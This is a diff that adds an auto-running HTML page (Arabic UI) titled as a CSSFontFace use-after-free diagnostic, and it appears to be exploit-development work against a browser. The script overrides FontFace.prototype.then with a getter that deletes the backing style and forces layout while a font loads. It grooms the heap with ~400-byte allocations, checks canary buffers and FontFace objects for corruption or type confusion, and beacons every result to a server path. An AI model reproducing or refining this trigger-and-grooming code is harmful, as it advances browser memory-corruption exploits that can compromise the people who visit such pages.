@@ -1,0 +1,329 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl"><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-store">
+<title>V994c — CSSFontFace UAF diagnostic (same TTF, callback logger, grooming)</title>
+<style>body{background:#090b10;color:#e6edf3;font:14px/1.5 system-ui,Segoe UI,Arial;margin:0;padding:16px}
+h1{font-size:18px;color:#7ee787}pre{background:#0d1117;border:1px solid #22303f;border-radius:8px;padding:8px;font-size:11px;white-space:pre-wrap;max-height:500px;overflow:auto}
+.ok{color:#7ee787}.bad{color:#ff7b72}.warn{color:#d2a8ff}
+button{background:#1b2a3f;color:#9ecbff;border:1px solid #2d3a4d;padding:12px 24px;font-size:16px;border-radius:8px;cursor:pointer;margin:8px 0}
+</style></head><body>
+<h1>V994c — CSSFontFace UAF diagnostic (same TTF, callback logger, grooming)</h1>
+<div id="st" class="bad">جارٍ...</div>
+<button onclick="runDiag()">تشغيل Diagnostic</button>
+<pre id="out"></pre>
+<script>
+function qs(name, def) {
+  var m = location.search.match(new RegExp('[?&]' + name + '=([^&]*)'));
+  return m ? decodeURIComponent(m[1]) : def;
+}
+var RUN = qs('cb', '994cy');
+var MAX_ITERS = 10;
+
+function bk(tag, body) {
+  try {
+    var im = new Image();
+    im.src = '/beacon/' + tag + '?d=' + encodeURIComponent(body) + '&t=' + Date.now() + '&s=1&run=' + RUN;
+  } catch(e) {}
+}
+function say(s) { var o = document.getElementById('out'); if(o) o.textContent += s + '\n'; }
+
+var results = [];
+var currentIter = 0;
+
+// Callback logger: track which FontFaces had their .then getter called
+var callbackLog = [];
+
+function createCanary() {
+  var arr = [];
+  for (var i = 0; i < 100; i++) {
+    var ab = new ArrayBuffer(400);
+    var u32 = new Uint32Array(ab);
+    for (var j = 0; j < u32.length; j++) u32[j] = 0xdeadbeef;
+    arr.push(ab);
+  }
+  return arr;
+}
+
+function canaryChecksum(arr) {
+  var sum = 0;
+  for (var i = 0; i < arr.length; i++) {
+    var u32 = new Uint32Array(arr[i]);
+    for (var j = 0; j < u32.length; j++) sum = (sum + u32[j]) >>> 0;
+  }
+  return sum;
+}
+
+// Grooming: allocate objects of different types in ~400 byte size class
+function groomHeap(n) {
+  var arr = [];
+  for (var i = 0; i < n; i++) {
+    // Mix of types to test type confusion
+    if (i % 3 === 0) arr.push(new ArrayBuffer(384));
+    else if (i % 3 === 1) arr.push(new Uint8Array(384));
+    else arr.push({a: i, b: 0xdeadbeef, c: 'groom', d: [1,2,3]});
+  }
+  return arr;
+}
+
+function runOneIteration(iterNum) {
+  return new Promise(function(resolve) {
+    say('=== Iteration ' + (iterNum+1) + '/' + MAX_ITERS + ' ===');
+    bk('ITER', RUN + '|iter=' + (iterNum+1) + '/10');
+
+    // Clean up
+    var oldStyle = document.getElementById('victim-style');
+    if (oldStyle) oldStyle.remove();
+
+    // Canary
+    var canary = createCanary();
+    var canaryBefore = canaryChecksum(canary);
+
+    // Grooming pre-trigger
+    var groomPre = groomHeap(32);
+
+    // Step 1: Create victim style
+    var style = document.createElement('style');
+    style.id = 'victim-style';
+    style.textContent = '@font-face { font-family: "testfont' + iterNum + '"; src: url(/assets/fonts/p445-font.ttf) format("truetype"); }';
+    document.head.appendChild(style);
+
+    // Step 2: Install .then getter with callback logging
+    var getterCalled = 0;
+    var getterTimestamp = 0;
+    var styleRemoved = false;
+    var layoutForced = false;
+    var getterError = null;
+    var callbackLogBefore = callbackLog.length;
+
+    Object.defineProperty(FontFace.prototype, 'then', {
+      get: function() {
+        getterCalled++;
+        getterTimestamp = performance.now();
+        // Log which FontFace triggered the getter
+        try {
+          callbackLog.push({face: this, time: getterTimestamp, iter: iterNum+1});
+        } catch(e) {}
+        try {
+          var el = document.getElementById('victim-style');
+          if (el) { el.remove(); styleRemoved = true; }
+        } catch(e) { getterError = String(e); }
+        try { document.body.offsetHeight; layoutForced = true; } catch(e) { if(!getterError) getterError = String(e); }
+        return undefined;
+      },
+      configurable: true
+    });
+
+    // Step 3: Create THREE FontFaces with SAME TTF (ensure all load)
+    var faceA = new FontFace('testfontA_' + iterNum, 'url(/assets/fonts/p445-font.ttf)');
+    var faceB = new FontFace('testfontB_' + iterNum, 'url(/assets/fonts/p445-font.ttf)');
+    var faceC = new FontFace('testfontC_' + iterNum, 'url(/assets/fonts/p445-font.ttf)');
+    document.fonts.add(faceA);
+    document.fonts.add(faceB);
+    document.fonts.add(faceC);
+
+    var fontsSizeBefore = document.fonts.size;
+    say('  fonts.size before=' + fontsSizeBefore);
+
+    // Step 4: Trigger UAF via faceA.load()
+    var t0 = performance.now();
+    bk('TRIGGER', RUN + '|iter=' + (iterNum+1) + '|triggering');
+
+    faceA.load().then(function() {
+      var t1 = performance.now();
+      var fontsSizeAfterLoad = document.fonts.size;
+      var canaryAfter = canaryChecksum(canary);
+      var callbackLogAfter = callbackLog.length;
+      var callbacksDuringTrigger = callbackLogAfter - callbackLogBefore;
+
+      say('  faceA.load() resolved. timing=' + (t1-t0).toFixed(1) + 'ms getter@' + (getterTimestamp-t0).toFixed(1) + 'ms');
+      say('  getterCalled=' + getterCalled + ' styleRemoved=' + styleRemoved + ' layoutForced=' + layoutForced);
+      say('  faceA=' + faceA.status + ' faceB=' + faceB.status + ' faceC=' + faceC.status);
+      say('  fonts.size: before=' + fontsSizeBefore + ' after=' + fontsSizeAfterLoad);
+      say('  canary: before=' + canaryBefore + ' after=' + canaryAfter + ' changed=' + (canaryBefore !== canaryAfter ? 'YES' : 'no'));
+      say('  callbackLog: before=' + callbackLogBefore + ' after=' + callbackLogAfter + ' (+' + callbacksDuringTrigger + ')');
+
+      // UAF indicators
+      var indicators = [];
+      if (getterCalled > 1) indicators.push('getterCount>1');
+      if (getterError) indicators.push('getterError');
+      if (canaryBefore !== canaryAfter) indicators.push('CANARY_CHANGED');
+      if (callbacksDuringTrigger > 1) indicators.push('MULTI_CALLBACK_DURING_TRIGGER');
+
+      // faceB property access (second client)
+      var faceBPropsOk = true;
+      var faceBProps = '';
+      try {
+        faceBProps = faceB.family + '|' + faceB.style + '|' + faceB.weight + '|' + faceB.status;
+        say('  faceB props: ' + faceBProps);
+      } catch(e) {
+        faceBPropsOk = false;
+        indicators.push('faceB_PROP_ERROR');
+        say('  faceB property access ERROR: ' + e);
+      }
+
+      // faceC property access (third client — callback logger)
+      var faceCPropsOk = true;
+      var faceCProps = '';
+      try {
+        faceCProps = faceC.family + '|' + faceC.style + '|' + faceC.weight + '|' + faceC.status;
+        say('  faceC props: ' + faceCProps);
+      } catch(e) {
+        faceCPropsOk = false;
+        indicators.push('faceC_PROP_ERROR');
+        say('  faceC property access ERROR: ' + e);
+      }
+
+      // Check if faceB/faceC status is unexpected (type confusion indicator)
+      // After load, faceA should be 'loaded', faceB and faceC may be 'loaded' or 'unloaded'
+      // If any shows an unexpected value, it may indicate type confusion
+      var validStatuses = ['unloaded', 'loading', 'loaded', 'error'];
+      if (validStatuses.indexOf(faceB.status) === -1) indicators.push('faceB_INVALID_STATUS');
+      if (validStatuses.indexOf(faceC.status) === -1) indicators.push('faceC_INVALID_STATUS');
+
+      // Grooming post-trigger
+      var groomPost = groomHeap(32);
+
+      // Re-check canary after grooming
+      var canaryAfterGroom = canaryChecksum(canary);
+      if (canaryAfterGroom !== canaryAfter) indicators.push('CANARY_CHANGED_POST_GROOM');
+
+      var iterResult = {
+        iter: iterNum + 1,
+        getterCalled: getterCalled,
+        getterError: getterError,
+        styleRemoved: styleRemoved,
+        layoutForced: layoutForced,
+        faceAStatus: faceA.status,
+        faceBStatus: faceB.status,
+        faceCStatus: faceC.status,
+        fontsSizeBefore: fontsSizeBefore,
+        fontsSizeAfterLoad: fontsSizeAfterLoad,
+        canaryBefore: canaryBefore,
+        canaryAfter: canaryAfter,
+        canaryAfterGroom: canaryAfterGroom,
+        canaryChanged: (canaryBefore !== canaryAfter),
+        faceBPropsOk: faceBPropsOk,
+        faceCPropsOk: faceCPropsOk,
+        callbacksDuringTrigger: callbacksDuringTrigger,
+        timing: (t1 - t0).toFixed(1),
+        getterTiming: (getterTimestamp - t0).toFixed(1),
+        indicators: indicators
+      };
+      results.push(iterResult);
+
+      bk('RESULT', RUN + '|iter=' + (iterNum+1)
+                 + '|getter=' + getterCalled
+                 + '|styleRemoved=' + (styleRemoved?1:0)
+                 + '|layoutForced=' + (layoutForced?1:0)
+                 + '|faceA=' + faceA.status
+                 + '|faceB=' + faceB.status
+                 + '|faceC=' + faceC.status
+                 + '|fontsBefore=' + fontsSizeBefore
+                 + '|fontsAfter=' + fontsSizeAfterLoad
+                 + '|canaryChanged=' + (canaryBefore !== canaryAfter ? 1 : 0)
+                 + '|faceBPropsOk=' + (faceBPropsOk?1:0)
+                 + '|faceCPropsOk=' + (faceCPropsOk?1:0)
+                 + '|callbacksDuringTrigger=' + callbacksDuringTrigger
+                 + '|getterTiming=' + (getterTimestamp-t0).toFixed(1)
+                 + '|timing=' + (t1-t0).toFixed(1)
+                 + '|indicators=' + (indicators.length > 0 ? indicators.join(',') : 'none'));
+
+      // Cleanup
+      try { document.fonts.delete(faceA); } catch(e) {}
+      try { document.fonts.delete(faceB); } catch(e) {}
+      try { document.fonts.delete(faceC); } catch(e) {}
+      var s = document.getElementById('victim-style');
+      if (s) s.remove();
+
+      resolve(iterResult);
+    }).catch(function(e) {
+      say('  faceA.load() rejected: ' + e);
+      bk('REJECTED', RUN + '|iter=' + (iterNum+1) + '|' + String(e).slice(0,100));
+      results.push({ iter: iterNum+1, error: String(e) });
+      resolve({ iter: iterNum+1, error: String(e) });
+    });
+  });
+}
+
+function runAllIterations() {
+  var st = document.getElementById('st');
+  st.className = 'warn';
+  st.textContent = 'جارٍ... 0/' + MAX_ITERS;
+  say('V994c — CSSFontFace UAF diagnostic');
+  say('3 FontFaces (same TTF), ' + MAX_ITERS + ' iterations, canary (100x400B), grooming');
+  bk('BOOT', RUN + '|V994c diag|iters=' + MAX_ITERS + '|faces=3|canary=100x400|grooming=on');
+
+  var chain = Promise.resolve();
+  for (var i = 0; i < MAX_ITERS; i++) {
+    (function(idx) {
+      chain = chain.then(function() {
+        return runOneIteration(idx).then(function() {
+          var st = document.getElementById('st');
+          st.textContent = 'جارٍ... ' + (idx+1) + '/' + MAX_ITERS;
+        });
+      });
+    })(i);
+  }
+
+  chain.then(function() {
+    say('\n=== SUMMARY ===');
+    var getterTotal = results.reduce(function(a,r){return a+(r.getterCalled||0);},0);
+    var uafIndicators = results.reduce(function(a,r){return a+(r.indicators && r.indicators.length > 0 ? 1 : 0);},0);
+    var canaryChanges = results.reduce(function(a,r){return a+(r.canaryChanged?1:0);},0);
+    var faceBCorruptions = results.reduce(function(a,r){return a+(r.faceBPropsOk===false?1:0);},0);
+    var faceCCorruptions = results.reduce(function(a,r){return a+(r.faceCPropsOk===false?1:0);},0);
+    var multiCallbacks = results.reduce(function(a,r){return a+(r.callbacksDuringTrigger>1?1:0);},0);
+    var crashes = MAX_ITERS - results.length;
+
+    say('Total iterations: ' + results.length + '/' + MAX_ITERS);
+    say('Total getter calls: ' + getterTotal);
+    say('UAF indicator iterations: ' + uafIndicators);
+    say('Canary changes: ' + canaryChanges);
+    say('faceB corruptions: ' + faceBCorruptions);
+    say('faceC corruptions: ' + faceCCorruptions);
+    say('Multi-callback during trigger: ' + multiCallbacks);
+    say('Crashes: ' + crashes);
+
+    for (var r of results) {
+      if (r.error) { say('  iter' + r.iter + ': ERROR ' + r.error.slice(0,60)); continue; }
+      say('  iter' + r.iter + ': getter=' + r.getterCalled
+          + ' canary=' + (r.canaryChanged?'CHANGED':'ok')
+          + ' faceB=' + (r.faceBPropsOk?'ok':'CORRUPT')
+          + ' faceC=' + (r.faceCPropsOk?'ok':'CORRUPT')
+          + ' callbacks=' + r.callbacksDuringTrigger
+          + ' indicators=' + (r.indicators.length > 0 ? r.indicators.join(',') : 'none'));
+    }
+
+    bk('SUMMARY', RUN + '|iters=' + results.length
+               + '|getterTotal=' + getterTotal
+               + '|uafIndicators=' + uafIndicators
+               + '|canaryChanges=' + canaryChanges
+               + '|faceBCorruptions=' + faceBCorruptions
+               + '|faceCCorruptions=' + faceCCorruptions
+               + '|multiCallbacks=' + multiCallbacks
+               + '|crashes=' + crashes);
+
+    var verdict;
+    if (canaryChanges > 0 || faceBCorruptions > 0 || faceCCorruptions > 0) verdict = 'UAF_LIKELY';
+    else if (multiCallbacks > 0) verdict = 'UAF_SUSPECTED';
+    else if (uafIndicators > 0) verdict = 'UAF_SUSPECTED';
+    else if (getterTotal === MAX_ITERS) verdict = 'TRIGGER_STABLE_NO_UAF_YET';
+    else verdict = 'UAF_UNCONFIRMED';
+
+    bk('VERDICT', RUN + '|verdict=' + verdict);
+    bk('DONE', RUN + '|complete');
+
+    var st = document.getElementById('st');
+    st.className = (verdict === 'UAF_LIKELY') ? 'ok' : 'bad';
+    st.textContent = verdict + ' (canary=' + canaryChanges + ' faceBCorrupt=' + faceBCorruptions + ' multiCb=' + multiCallbacks + ')';
+    say('\nVERDICT: ' + verdict);
+  });
+}
+
+function runDiag() {
+  runAllIterations();
+}
+
+setTimeout(function() { runDiag(); }, 1000);
+</script>
+</body></html>
